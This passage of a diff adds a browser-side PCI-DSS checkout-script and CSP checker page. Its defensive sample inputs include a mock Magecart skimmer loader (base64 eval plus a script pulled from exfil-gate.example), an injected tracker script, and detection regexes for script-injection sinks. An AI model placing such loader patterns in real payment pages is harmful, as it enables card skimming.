@@ -1,0 +1,699 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>PCI-DSS v4.0.1 Req 6.4.3 Checkout Script &amp; SRI/CSP Quick Checker — PayPageGuard</title>
+  <meta name="description" content="Free 100% client-side PCI-DSS v4.0.1 Requirement 6.4.3 & 11.6.1 checkout page script, SRI, and CSP quick checker. Paste payment-page HTML to detect unauthorized scripts, missing SRI/crossorigin, floating @latest CDNs, weak CSPs, and dynamic Stripe.js/PayPal PSP loaders — zero server upload." />
+  <meta name="keywords" content="PCI-DSS 4.0.1 6.4.3 checker, payment page script inventory, SRI crossorigin checker, CSP linter checkout, Magecart script audit, PayPageGuard GitHub Action, PCI 11.6.1" />
+  <link rel="canonical" href="https://maffiay.github.io/outbound-armor-b2b-domain-kyb-mcp/tools/pci-643-script-checker/" />
+  <meta property="og:type" content="website" />
+  <meta property="og:title" content="PCI-DSS v4.0.1 Req 6.4.3 Checkout Script &amp; SRI/CSP Quick Checker" />
+  <meta property="og:description" content="Paste checkout HTML for an instant browser-side PCI-DSS 6.4.3 risk audit, live SHA-384 inline script hashing, smart Stripe.js/PayPal dynamic PSP detection, and starter .pci-script-inventory.json export." />
+  <meta property="og:url" content="https://maffiay.github.io/outbound-armor-b2b-domain-kyb-mcp/tools/pci-643-script-checker/" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="PCI-DSS v4.0.1 Req 6.4.3 Checkout Script &amp; SRI/CSP Quick Checker" />
+  <meta name="twitter:description" content="Instant client-side checkout script inventory, SRI, CSP & Magecart sink audit. Powered by PayPageGuard." />
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@type": "SoftwareApplication",
+    "name": "PCI-DSS v4.0.1 Req 6.4.3 Checkout Script & SRI/CSP Quick Checker",
+    "applicationCategory": "SecurityApplication",
+    "operatingSystem": "Web Browser (100% Client-Side)",
+    "url": "https://maffiay.github.io/outbound-armor-b2b-domain-kyb-mcp/tools/pci-643-script-checker/",
+    "offers": {
+      "@type": "Offer",
+      "price": "0",
+      "priceCurrency": "USD"
+    },
+    "description": "Zero-upload browser security auditor for PCI-DSS v4.0.1 Requirement 6.4.3 payment-page script authorization, Subresource Integrity (SRI), Content-Security-Policy (CSP), and dynamic PSP loaders."
+  }
+  </script>
+  <style>
+    :root {
+      --bg: #080d14;
+      --surface: #101826;
+      --surface-2: #162133;
+      --border: #24334b;
+      --text: #eef3fb;
+      --muted: #93a7c2;
+      --cyan: #38bdf8;
+      --green: #10b981;
+      --amber: #f59e0b;
+      --red: #f43f5e;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      --sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Inter, Roboto, Helvetica, Arial, sans-serif;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: var(--sans);
+      background:
+        radial-gradient(900px 420px at 88% -8%, rgba(56, 189, 248, 0.14), transparent 60%),
+        radial-gradient(760px 380px at 10% -6%, rgba(244, 63, 94, 0.1), transparent 58%),
+        var(--bg);
+      color: var(--text);
+      line-height: 1.55;
+    }
+    a { color: var(--cyan); text-decoration: none; }
+    a:hover { text-decoration: underline; }
+    .wrap { max-width: 1180px; margin: 0 auto; padding: 22px 18px 68px; }
+    header {
+      display: flex; justify-content: space-between; align-items: center; gap: 14px; flex-wrap: wrap;
+      padding-bottom: 16px; border-bottom: 1px solid var(--border);
+    }
+    .brand { display: flex; align-items: center; gap: 12px; }
+    .mark {
+      width: 40px; height: 40px; border-radius: 10px;
+      background: linear-gradient(135deg, #0284c7, #10b981);
+      display: grid; place-items: center; font-weight: 800; font-size: 14px; color: #fff;
+    }
+    .brand h1 { margin: 0; font-size: 17px; }
+    .brand small { display: block; font-size: 12px; color: var(--muted); }
+    .nav { display: flex; gap: 8px; flex-wrap: wrap; }
+    .btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 6px;
+      padding: 8px 13px; border-radius: 9px; font-weight: 600; font-size: 13px;
+      border: 1px solid var(--border); background: var(--surface-2); color: var(--text);
+      cursor: pointer; transition: 0.15s ease; text-decoration: none !important;
+    }
+    .btn:hover { border-color: var(--cyan); background: #1e2d44; }
+    .btn-primary { background: linear-gradient(135deg, #0284c7, #0ea5e9); border-color: #38bdf8; color: #fff; }
+    .btn-emerald { background: linear-gradient(135deg, #059669, #10b981); border-color: #34d399; color: #fff; }
+    .eyebrow {
+      display: inline-flex; align-items: center; gap: 7px; font-size: 12px; font-weight: 700;
+      font-family: var(--mono); color: #7dd3fc; background: rgba(56, 189, 248, 0.12);
+      border: 1px solid rgba(56, 189, 248, 0.35); padding: 4px 11px; border-radius: 999px;
+    }
+    .hero { padding: 24px 0 16px; }
+    .hero h2 { margin: 12px 0 8px; font-size: clamp(24px, 3.8vw, 37px); line-height: 1.15; letter-spacing: -0.02em; }
+    .hero p { margin: 0; color: var(--muted); max-width: 840px; font-size: 14.5px; }
+    .sample-row { display: flex; gap: 8px; flex-wrap: wrap; margin-top: 14px; }
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 18px; align-items: start; margin-top: 16px; }
+    .card {
+      background: var(--surface); border: 1px solid var(--border); border-radius: 14px;
+      padding: 18px 20px; margin-bottom: 16px;
+    }
+    .card h3 { margin: 0 0 10px; font-size: 15.5px; display: flex; justify-content: space-between; align-items: center; gap: 8px; }
+    .hint { font-size: 12.5px; color: var(--muted); margin: 0 0 10px; }
+    label { display: block; font-size: 12px; font-weight: 600; color: #cbd5e1; margin: 10px 0 5px; }
+    textarea, input {
+      width: 100%; background: var(--bg); color: var(--text); border: 1px solid var(--border);
+      border-radius: 9px; padding: 10px 12px; font-size: 12.5px; font-family: var(--mono);
+    }
+    textarea { min-height: 250px; line-height: 1.48; resize: vertical; }
+    .score-banner {
+      border-radius: 12px; padding: 14px 16px; border: 1px solid var(--border);
+      display: flex; justify-content: space-between; align-items: center; gap: 14px; flex-wrap: wrap;
+      margin-bottom: 14px;
+    }
+    .score-banner.fail { background: rgba(244, 63, 94, 0.14); border-color: rgba(244, 63, 94, 0.5); }
+    .score-banner.warn { background: rgba(245, 158, 11, 0.14); border-color: rgba(245, 158, 11, 0.5); }
+    .score-banner.pass { background: rgba(16, 185, 129, 0.14); border-color: rgba(16, 185, 129, 0.5); }
+    .score-big { font-family: var(--mono); font-size: 28px; font-weight: 900; }
+    .kpis { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin-bottom: 14px; }
+    .kpi { background: var(--surface-2); border: 1px solid var(--border); border-radius: 10px; padding: 9px 10px; text-align: center; }
+    .kpi .v { font-family: var(--mono); font-size: 18px; font-weight: 800; }
+    .kpi .k { font-size: 11px; color: var(--muted); }
+    .finding-list { list-style: none; padding: 0; margin: 0; }
+    .finding-list li {
+      padding: 10px 12px; border-radius: 9px; border: 1px solid var(--border);
+      background: var(--surface-2); margin-bottom: 8px; font-size: 12.8px;
+    }
+    .sev {
+      display: inline-block; font-family: var(--mono); font-size: 10.5px; font-weight: 800;
+      padding: 2px 7px; border-radius: 5px; margin-right: 6px;
+    }
+    .sev.CRITICAL { background: rgba(244, 63, 94, 0.22); color: #fda4af; }
+    .sev.HIGH { background: rgba(245, 158, 11, 0.22); color: #fcd34d; }
+    .sev.MEDIUM { background: rgba(56, 189, 248, 0.2); color: #7dd3fc; }
+    .sev.INFO { background: rgba(16, 185, 129, 0.2); color: #6ee7b7; }
+    .table-wrap { overflow-x: auto; border: 1px solid var(--border); border-radius: 9px; }
+    table { width: 100%; border-collapse: collapse; font-size: 12px; }
+    th, td { text-align: left; padding: 8px 9px; border-bottom: 1px solid var(--border); }
+    th { background: var(--surface-2); color: var(--muted); font-size: 11px; text-transform: uppercase; }
+    td.mono { font-family: var(--mono); word-break: break-all; }
+    pre.code-out {
+      background: var(--bg); border: 1px solid var(--border); border-radius: 9px;
+      padding: 12px; font-family: var(--mono); font-size: 11.5px; overflow-x: auto; max-height: 220px; margin: 8px 0 0;
+    }
+    .cta-box {
+      background: linear-gradient(135deg, rgba(14, 165, 233, 0.14), rgba(16, 185, 129, 0.12) 60%, var(--surface));
+      border: 1px solid rgba(56, 189, 248, 0.45); border-radius: 16px; padding: 22px 24px;
+      display: grid; grid-template-columns: 1.5fr 1fr; gap: 18px; align-items: center; margin-top: 8px;
+    }
+    .cta-box h3 { margin: 0 0 8px; font-size: 19px; display: block; }
+    .cta-bullets { margin: 10px 0 0; padding-left: 18px; font-size: 13px; color: #dbeafe; }
+    .cta-bullets li { margin-bottom: 4px; }
+    .price-box {
+      background: rgba(8, 13, 20, 0.78); border: 1px solid var(--border); border-radius: 12px;
+      padding: 16px; text-align: center;
+    }
+    .price-big { font-family: var(--mono); font-size: 29px; font-weight: 900; color: #38bdf8; }
+    .cta-btns { display: flex; flex-direction: column; gap: 8px; margin-top: 12px; }
+    footer {
+      margin-top: 30px; padding-top: 16px; border-top: 1px solid var(--border);
+      display: flex; justify-content: space-between; flex-wrap: wrap; gap: 10px; font-size: 12px; color: var(--muted);
+    }
+    @media (max-width: 940px) {
+      .grid-2, .cta-box { grid-template-columns: 1fr; }
+      .kpis { grid-template-columns: repeat(2, 1fr); }
+    }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <header>
+      <div class="brand">
+        <div class="mark">PG</div>
+        <div>
+          <h1>PCI-DSS v4.0.1 Req 6.4.3 Quick Checker</h1>
+          <small>100% Client-Side Checkout Script, SRI &amp; CSP Risk Auditor · Powered by PayPageGuard</small>
+        </div>
+      </div>
+      <div class="nav">
+        <a class="btn" href="../">&larr; Free Tools Hub</a>
+        <a class="btn btn-primary" href="#paypageguard-pro">Automate in GitHub Actions ($39 Pro) &rarr;</a>
+      </div>
+    </header>
+
+    <section class="hero">
+      <div class="eyebrow">ZERO SERVER UPLOAD &bull; WEBCRYPTO SHA-384 &bull; SMART DYNAMIC PSP LOADER DETECTION</div>
+      <h2>Audit Your Checkout HTML for PCI-DSS 4.0.1 Req 6.4.3 &amp; 11.6.1 Risks in 3 Seconds</h2>
+      <p>
+        Paste any payment-page HTML (or rendered checkout view-source) plus your optional <code>Content-Security-Policy</code> header.
+        Instantly spot unauthorized external scripts, missing SRI/<code>crossorigin</code>, floating <code>@latest</code> CDNs,
+        Magecart-style dynamic script sinks, and weak CSP directives — while properly exempting rotating PSP loaders like <code>js.stripe.com/v3/</code> via CSP!
+      </p>
+      <div class="sample-row">
+        <button type="button" class="btn" data-sample="vulnerable">🚨 Load Vulnerable Checkout Sample</button>
+        <button type="button" class="btn" data-sample="hardened">✅ Load Hardened PCI 4.0.1 Sample</button>
+        <button type="button" class="btn" data-sample="magecart">☠️ Load Magecart Skimmer Sample</button>
+      </div>
+    </section>
+
+    <div class="grid-2">
+      <!-- INPUTS -->
+      <section class="card">
+        <h3>1. Paste Payment-Page HTML &amp; CSP <span style="font-size:11.5px;color:var(--muted);font-weight:400;">Runs 100% locally</span></h3>
+        <label for="inpHtml">Checkout Page HTML / Template Source</label>
+        <textarea id="inpHtml" spellcheck="false"></textarea>
+
+        <label for="inpCsp">HTTP <code>Content-Security-Policy</code> Header (optional — also detects <code>&lt;meta http-equiv&gt;</code>)</label>
+        <input id="inpCsp" type="text" placeholder="default-src 'self'; script-src 'self' https://js.stripe.com; object-src 'none'; base-uri 'self'" />
+
+        <label for="inpAllow">Authorized Script Domains Allowlist (comma-separated)</label>
+        <input id="inpAllow" type="text" value="js.stripe.com, cdn.jsdelivr.net" />
+
+        <div style="display:flex;gap:8px;flex-wrap:wrap;margin-top:12px;">
+          <button type="button" class="btn btn-primary" id="btnAudit">Run PCI 6.4.3 Audit</button>
+          <button type="button" class="btn" id="btnCopyInv">Copy Draft .pci-script-inventory.json</button>
+        </div>
+      </section>
+
+      <!-- AUDIT REPORT -->
+      <section>
+        <div class="card">
+          <h3>2. Instant PCI-DSS v4.0.1 Risk Scorecard</h3>
+          <div id="scoreBanner" class="score-banner fail"></div>
+          <div class="kpis" id="kpiRow"></div>
+          <ul class="finding-list" id="findingsList"></ul>
+        </div>
+
+        <div class="card">
+          <h3>3. Detected Payment-Page Script Inventory</h3>
+          <p class="hint">Non-executable data blocks (such as <code>application/ld+json</code>) are automatically excluded to eliminate false positives. Inline executable scripts receive real browser WebCrypto <code>sha384-</code> digests.</p>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr><th>#</th><th>Kind</th><th>Source / Inline SHA-384</th><th>Integrity Method</th><th>Status</th></tr>
+              </thead>
+              <tbody id="scriptTableBody"></tbody>
+            </table>
+          </div>
+          <pre class="code-out" id="invPreview"></pre>
+        </div>
+      </section>
+    </div>
+
+    <!-- PRO CTA -->
+    <section class="cta-box" id="paypageguard-pro" aria-label="PayPageGuard GitHub Action Pro">
+      <div>
+        <div class="eyebrow" style="margin-bottom:8px;">STOP PAYING $99–$2,500/MO FOR INTRUSIVE BROWSER SAAS AGENTS</div>
+        <h3>Automate Req 6.4.3 &amp; 11.6.1 on Every PR with PayPageGuard GitHub Action</h3>
+        <p style="margin:0;color:#cbd5e1;font-size:13.5px;">
+          This quick checker runs an instant client-side preview. To block unapproved scripts before merge AND run scheduled Req 11.6.1 live tamper diffs with QSA-ready evidence, run <strong>PayPageGuard</strong> (zero-dependency Node 24 GitHub Action):
+        </p>
+        <ul class="cta-bullets">
+          <li><strong>Free Core (MIT)</strong>: PR inline annotations (<code>::error</code>), 14 PCI-DSS 4.0.1 rules across HTML/JSX/TSX/Vue/Liquid + CSP config linter</li>
+          <li><strong>Pro Team Org ($39 One-Time / &yen;268)</strong>: 100% offline ES256 key (zero telemetry), unlimited monorepo files &amp; live URLs, Req 11.6.1 SHA-384 baseline tamper-diff, SHA-256 sealed QSA Evidence Report + Auditor CSV + GitHub Security SARIF 2.1.0</li>
+          <li><strong>Agency Multi-Org ($99 One-Time / &yen;688)</strong>: Unlimited client checkout repositories &amp; QSA consultant engagements</li>
+        </ul>
+        <p style="margin:10px 0 0;font-size:11.8px;color:var(--muted);">
+          <em>Honest QSA Scope Note: Static/HTML and server-delivered HTTP checks verify templates, SRI/CSP, and server payloads; pair with a CSP <code>report-to</code> endpoint or WAF for post-load browser DOM scripts.</em>
+        </p>
+      </div>
+      <div class="price-box">
+        <div style="font-size:12px;color:#6ee7b7;font-weight:700;">100% OFFLINE ES256 LICENSE &bull; $0/MO</div>
+        <div class="price-big">$39 <span style="font-size:14px;color:var(--muted);font-weight:600;">one-time</span></div>
+        <div style="font-size:12px;color:var(--muted);">Team Org Unlimited Repos (or &yen;268 on 面包多)</div>
+        <div class="cta-btns">
+          <a id="ctaKofi" class="btn btn-primary" href="https://ko-fi.com/" target="_blank" rel="noopener noreferrer">Get PayPageGuard Pro on Ko-fi ($39) &rarr;</a>
+          <a id="ctaMbd" class="btn btn-emerald" href="https://mbd.pub/" target="_blank" rel="noopener noreferrer">面包多国内买断 (&yen;268 离线激活码)</a>
+          <button type="button" class="btn" id="btnCopyYaml">Copy GitHub Action Workflow YAML</button>
+        </div>
+      </div>
+    </section>
+
+    <footer>
+      <div>PayPageGuard Quick Checker &bull; Pure browser execution, zero HTML submitted to any server.</div>
+      <div><a href="../">Free Tools Hub</a> &middot; <a href="./../dev-tools-hub/">Offline Dev Tools</a> &middot; <a href="../../">OutboundArmor Root</a></div>
+    </footer>
+  </div>
+
+  <script>
+    const CHECKOUT_CONFIG = {
+      kofiLiveUrl: 'CHECKOUT_URL_SLOT',
+      kofiFallbackUrl: 'https://ko-fi.com/',
+      mbdLiveUrl: 'CHECKOUT_URL_SLOT',
+      mbdFallbackUrl: 'https://mbd.pub/'
+    };
+
+    (function wireCheckout() {
+      const setLink = (id, live, fb) => {
+        const el = document.getElementById(id);
+        const s = String(live || '').trim();
+        el.href = s && s !== 'CHECKOUT_URL_SLOT' && /^https?:\/\//i.test(s) ? s : fb;
+      };
+      setLink('ctaKofi', CHECKOUT_CONFIG.kofiLiveUrl, CHECKOUT_CONFIG.kofiFallbackUrl);
+      setLink('ctaMbd', CHECKOUT_CONFIG.mbdLiveUrl, CHECKOUT_CONFIG.mbdFallbackUrl);
+    })();
+
+    const DYNAMIC_PSP_PATTERNS = [
+      { name: 'Stripe.js', re: /^https:\/\/js\.stripe\.com\//i },
+      { name: 'PayPal JS SDK', re: /^https:\/\/(www\.)?paypal\.com\/sdk\/js/i },
+      { name: 'Braintree SDK', re: /^https:\/\/js\.braintreegateway\.com\//i },
+      { name: 'Adyen Web', re: /^https:\/\/checkoutshopper-(live|test)\.adyen\.com\//i },
+      { name: 'Square Web Payments', re: /^https:\/\/(sandbox\.)?web\.squarecdn\.com\//i },
+      { name: 'Klarna Payments', re: /^https:\/\/x\.klarnacdn\.net\/|js\.klarna\.com\//i },
+      { name: 'Checkout.com Frames', re: /^https:\/\/cdn\.checkout\.com\//i }
+    ];
+
+    const NON_EXEC_TYPES = new Set([
+      'application/json', 'application/ld+json', 'application/manifest+json',
+      'importmap', 'speculationrules', 'text/plain', 'text/template', 'text/html'
+    ]);
+
+    const SAMPLES = {
+      vulnerable: {
+        csp: "default-src 'self'; script-src 'self' 'unsafe-inline' * https://js.stripe.com",
+        allow: 'js.stripe.com, cdn.jsdelivr.net',
+        html: `<!doctype html>
+<html>
+<head>
+  <title>Checkout — Acme Store</title>
+  <!-- Rotating PSP loader: should use integrity_method: "csp" (NOT rigid SRI) -->
+  <script src="https://js.stripe.com/v3/"><\/script>
+  <!-- Missing crossorigin + unpinned floating CDN -->
+  <script src="https://cdn.jsdelivr.net/npm/cleave.js@1.6.0/dist/cleave.min.js" integrity="sha384-exampleDigestPlaceholder1234567890"><\/script>
+  <script src="https://unpkg.com/checkout-badge@latest/dist/widget.min.js"><\/script>
+  <!-- Insecure HTTP transport on payment page -->
+  <script src="http://cdn.legacy-metrics.example/pixel.js"><\/script>
+  <!-- Non-executable structured data (should NOT trigger false positive) -->
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"CheckoutPage"}<\/script>
+</head>
+<body>
+  <form id="payment-form"></form>
+  <script>
+    const s = document.createElement('script');
+    s.src = 'https://promo-tracker.example/inject.js';
+    document.head.appendChild(s);
+  <\/script>
+</body>
+</html>`
+      },
+      hardened: {
+        csp: "default-src 'self'; script-src 'self' https://js.stripe.com https://cdn.jsdelivr.net; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; report-to csp-endpoint",
+        allow: 'js.stripe.com, cdn.jsdelivr.net',
+        html: `<!doctype html>
+<html>
+<head>
+  <title>Hardened PCI 4.0.1 Checkout</title>
+  <script src="https://js.stripe.com/v3/"><\/script>
+  <script src="https://cdn.jsdelivr.net/npm/cleave.js@1.6.0/dist/cleave.min.js" integrity="sha384-7fA2e8fQ5m8pL9cX1sT4wR6nV2bK0yJ3hD8gZ5uM1qW9eP4aC7xN6vB2tY8rL0kQ" crossorigin="anonymous"><\/script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"WebPage","name":"Checkout"}<\/script>
+</head>
+<body>
+  <div id="card-element"></div>
+</body>
+</html>`
+      },
+      magecart: {
+        csp: '',
+        allow: 'js.stripe.com',
+        html: `<!doctype html>
+<html>
+<head>
+  <script src="https://js.stripe.com/v3/"><\/script>
+  <script src="//cdn-stat-cdn.example/gtm-patch.js"><\/script>
+</head>
+<body>
+  <form id="cc-form"><input name="cc-number" /></form>
+  <script>
+    // Suspicious obfuscated skimmer loader pattern
+    const payload = atob('Y29uc29sZS5sb2coInNraW1tZXIiKQ==');
+    eval(payload);
+    document.write('<script src="https://exfil-gate.example/collect.js"><\\/script>');
+  <\/script>
+</body>
+</html>`
+      }
+    };
+
+    const WORKFLOW_YAML = `name: PCI-DSS 6.4.3 Payment-Page Gate
+on: [pull_request]
+jobs:
+  paypage-guard:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: Maffiay/paypage-guard-action@v1
+        with:
+          paths: 'src/pages/checkout, public/checkout'
+          inventory-path: '.pci-script-inventory.json'
+          require-sri: 'true'
+          check-csp: 'true'
+          fail-on: 'high'
+          license-key: \${{ secrets.PAYPAGE_GUARD_LICENSE }}`;
+
+    function esc(s) {
+      return String(s ?? '').replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+    }
+
+    async function sha384Base64(text) {
+      if (globalThis.crypto?.subtle) {
+        const buf = await crypto.subtle.digest('SHA-384', new TextEncoder().encode(text));
+        let bin = '';
+        for (const b of new Uint8Array(buf)) bin += String.fromCharCode(b);
+        return 'sha384-' + btoa(bin);
+      }
+      return 'sha384-requires-https-webcrypto';
+    }
+
+    function detectDynamicPsp(url) {
+      for (const p of DYNAMIC_PSP_PATTERNS) {
+        if (p.re.test(url)) return p.name;
+      }
+      return null;
+    }
+
+    function isFloatingCdn(url) {
+      return /@latest\b|@(next|canary|beta)\b/i.test(url) ||
+        /^https?:\/\/(unpkg\.com|cdn\.jsdelivr\.net\/npm)\/[^/@]+(@\d+)?\//i.test(url);
+    }
+
+    let lastInventoryJson = '';
+
+    async function runAudit() {
+      const html = document.getElementById('inpHtml').value || '';
+      const headerCsp = (document.getElementById('inpCsp').value || '').trim();
+      const allowDomains = (document.getElementById('inpAllow').value || '')
+        .split(',')
+        .map((s) => s.trim().toLowerCase())
+        .filter(Boolean);
+
+      const doc = new DOMParser().parseFromString(html, 'text/html');
+      const metaCspEl = doc.querySelector('meta[http-equiv="Content-Security-Policy" i]');
+      const effectiveCsp = headerCsp || (metaCspEl ? metaCspEl.getAttribute('content') || '' : '');
+
+      const findings = [];
+      const inventoryScripts = [];
+      let scriptCounter = 0;
+
+      const scriptEls = Array.from(doc.querySelectorAll('script'));
+      for (const el of scriptEls) {
+        const typeAttr = (el.getAttribute('type') || '').trim().toLowerCase();
+        if (typeAttr && NON_EXEC_TYPES.has(typeAttr)) continue;
+
+        const rawSrc = (el.getAttribute('src') || '').trim();
+        const integrity = (el.getAttribute('integrity') || '').trim();
+        const crossorigin = el.getAttribute('crossorigin');
+
+        if (rawSrc) {
+          scriptCounter++;
+          const id = `SCRIPT-${String(scriptCounter).padStart(3, '0')}`;
+          const pspName = detectDynamicPsp(rawSrc);
+          let host = '';
+          let insecure = false;
+          if (/^http:\/\//i.test(rawSrc) || /^\/\//.test(rawSrc)) {
+            insecure = true;
+            findings.push({
+              rule: 'PCI-643-004', severity: 'CRITICAL',
+              title: `Insecure script transport: ${rawSrc}`,
+              fix: 'Upgrade to pinned HTTPS URL. Req 6.4.3 / 4.2.1 prohibits HTTP and protocol-relative script loads on payment pages.'
+            });
+          }
+          try {
+            host = new URL(rawSrc.startsWith('//') ? 'https:' + rawSrc : rawSrc, 'https://self.local').hostname.toLowerCase();
+          } catch {
+            host = rawSrc;
+          }
+
+          const isSameOrigin = host === 'self.local';
+          const isAuthorized = isSameOrigin || allowDomains.some((d) => host === d || host.endsWith('.' + d));
+          if (!isAuthorized) {
+            findings.push({
+              rule: 'PCI-643-001', severity: 'CRITICAL',
+              title: `Unauthorized external script domain: ${host}`,
+              fix: `Document business justification & owner for "${rawSrc}" in .pci-script-inventory.json, or remove it from checkout.`
+            });
+          }
+
+          if (isFloatingCdn(rawSrc)) {
+            findings.push({
+              rule: 'PCI-643-005', severity: 'HIGH',
+              title: `Floating / unpinned CDN version detected: ${rawSrc}`,
+              fix: 'Pin exact immutable semver (e.g. @1.6.0) + SHA-384 SRI so upstream package updates cannot silently alter checkout.'
+            });
+          }
+
+          const hasValidSri = /^sha(256|384|512)-[A-Za-z0-9+/=]{20,}$/.test(integrity);
+          let method = 'sri';
+          let status = 'PASS';
+
+          if (pspName) {
+            method = 'csp';
+            findings.push({
+              rule: 'PCI-643-PSP', severity: 'INFO',
+              title: `Dynamic PSP loader recognized (${pspName}): ${rawSrc}`,
+              fix: 'Rotating PSP SDKs should NOT use rigid SRI hashes (they break checkout on vendor rotation). Enforce integrity_method: "csp" + strict script-src.'
+            });
+            if (!isAuthorized || insecure) status = 'ACTION';
+          } else if (!isSameOrigin) {
+            if (!hasValidSri) {
+              status = 'FAIL';
+              findings.push({
+                rule: 'PCI-643-002', severity: 'HIGH',
+                title: `Missing valid Subresource Integrity (SRI) hash: ${rawSrc}`,
+                fix: 'Add integrity="sha384-..." and crossorigin="anonymous" to prove script integrity per Req 6.4.3.'
+              });
+            } else if (crossorigin === null) {
+              status = 'WARN';
+              findings.push({
+                rule: 'PCI-643-003', severity: 'MEDIUM',
+                title: `SRI script missing crossorigin="anonymous": ${rawSrc}`,
+                fix: 'Browsers ignore SRI on cross-origin scripts without CORS headers; add crossorigin="anonymous".'
+              });
+            }
+          }
+          if (!isAuthorized || insecure) status = 'FAIL';
+
+          inventoryScripts.push({
+            id,
+            kind: 'external',
+            src: rawSrc,
+            integrity_method: method,
+            sri: integrity || null,
+            owner: pspName ? 'payments-platform' : 'TBD-assign-owner',
+            business_justification: pspName
+              ? `Required ${pspName} tokenization loader for PCI-scoped checkout.`
+              : 'REQUIRED: Document why this script must execute on payment page.',
+            status
+          });
+        } else {
+          const code = el.textContent || '';
+          if (!code.trim()) continue;
+          scriptCounter++;
+          const id = `SCRIPT-${String(scriptCounter).padStart(3, '0')}`;
+          const digest = await sha384Base64(code);
+          findings.push({
+            rule: 'PCI-643-006', severity: 'HIGH',
+            title: `Unapproved inline executable <script> (${code.trim().length} chars)`,
+            fix: `Move inline JS to an external hashed file or authorize exact CSP hash '${digest}' in .pci-script-inventory.json.`
+          });
+
+          const sinkMatches = [];
+          if (/createElement\s*\(\s*['"`]script['"`]\s*\)/i.test(code)) sinkMatches.push("document.createElement('script')");
+          if (/\beval\s*\(/.test(code)) sinkMatches.push('eval()');
+          if (/new\s+Function\s*\(/.test(code)) sinkMatches.push('new Function()');
+          if (/document\.write\s*\([^)]*<script/i.test(code)) sinkMatches.push("document.write('<script')");
+          if (sinkMatches.length) {
+            findings.push({
+              rule: 'PCI-643-007', severity: 'CRITICAL',
+              title: `Dynamic script loader / unsafe execution sink: ${sinkMatches.join(', ')}`,
+              fix: 'Eliminate runtime script injection & eval sinks on checkout pages (primary Magecart / e-skimmer vector).'
+            });
+          }
+
+          inventoryScripts.push({
+            id,
+            kind: 'inline',
+            src: digest,
+            integrity_method: 'csp-hash',
+            owner: 'TBD-assign-owner',
+            business_justification: 'REQUIRED: Externalize or authorize this inline checkout script.',
+            status: 'FAIL'
+          });
+        }
+      }
+
+      // CSP Checks (PCI-1161-001 .. 003)
+      if (!effectiveCsp) {
+        findings.push({
+          rule: 'PCI-1161-001', severity: 'CRITICAL',
+          title: 'Missing Content-Security-Policy (CSP) header or meta policy',
+          fix: "Emit a strict Content-Security-Policy header on all payment pages restricting script-src to authorized origins + object-src 'none' + report-to."
+        });
+      } else {
+        const lowerCsp = effectiveCsp.toLowerCase();
+        const scriptSrcMatch = lowerCsp.match(/script-src\s+([^;]+)/);
+        const scriptSrc = scriptSrcMatch ? scriptSrcMatch[1] : '';
+        const weakTokens = [];
+        if (scriptSrc.includes("'unsafe-inline'") && !scriptSrc.includes("'strict-dynamic'")) weakTokens.push("'unsafe-inline'");
+        if (scriptSrc.includes("'unsafe-eval'")) weakTokens.push("'unsafe-eval'");
+        if (/(^|\s)\*(\s|$)/.test(scriptSrc)) weakTokens.push('* wildcard');
+        if (/(^|\s)http:/.test(scriptSrc)) weakTokens.push('http:');
+        if (/(^|\s)data:/.test(scriptSrc)) weakTokens.push('data:');
+        if (weakTokens.length) {
+          findings.push({
+            rule: 'PCI-1161-002', severity: 'HIGH',
+            title: `Weak CSP script-src directives: ${weakTokens.join(', ')}`,
+            fix: "Remove 'unsafe-inline', 'unsafe-eval', wildcards (*), and http:/data: from script-src so injected scripts cannot run."
+          });
+        }
+        const missingHardening = [];
+        if (!/object-src\s+'none'/.test(lowerCsp)) missingHardening.push("object-src 'none'");
+        if (!/base-uri\s+/.test(lowerCsp)) missingHardening.push("base-uri 'self'");
+        if (!/report-(to|uri)\s+/.test(lowerCsp)) missingHardening.push('report-to / report-uri');
+        if (missingHardening.length) {
+          findings.push({
+            rule: 'PCI-1161-003', severity: 'MEDIUM',
+            title: `CSP missing defense-in-depth directives: ${missingHardening.join(', ')}`,
+            fix: 'Add object-src, base-uri, and a CSP violation reporting endpoint to satisfy Req 11.6.1 alertability.'
+          });
+        }
+      }
+
+      // Compute score
+      const counts = { CRITICAL: 0, HIGH: 0, MEDIUM: 0, INFO: 0 };
+      for (const f of findings) counts[f.severity] = (counts[f.severity] || 0) + 1;
+      const penalty = counts.CRITICAL * 25 + counts.HIGH * 14 + counts.MEDIUM * 6;
+      const score = Math.max(0, 100 - penalty);
+      const grade = score >= 90 ? 'A' : score >= 75 ? 'B' : score >= 55 ? 'C' : score >= 35 ? 'D' : 'F';
+      const bannerCls = score >= 85 ? 'pass' : score >= 55 ? 'warn' : 'fail';
+
+      document.getElementById('scoreBanner').className = 'score-banner ' + bannerCls;
+      document.getElementById('scoreBanner').innerHTML = `
+        <div>
+          <div style="font-size:12px;color:var(--muted);font-family:var(--mono);">PCI-DSS v4.0.1 REQ 6.4.3 READINESS</div>
+          <div class="score-big">Grade ${grade} &middot; ${score}/100</div>
+        </div>
+        <div style="font-size:12.5px;max-width:300px;color:#dbeafe;">
+          ${score >= 85
+            ? 'Ready for baseline lock. Automate weekly Req 11.6.1 tamper diffs in CI.'
+            : 'Would FAIL a PCI-DSS v4.0.1 QSA review. Resolve Critical & High findings below.'}
+        </div>`;
+
+      document.getElementById('kpiRow').innerHTML = `
+        <div class="kpi"><div class="v">${inventoryScripts.length}</div><div class="k">Exec Scripts</div></div>
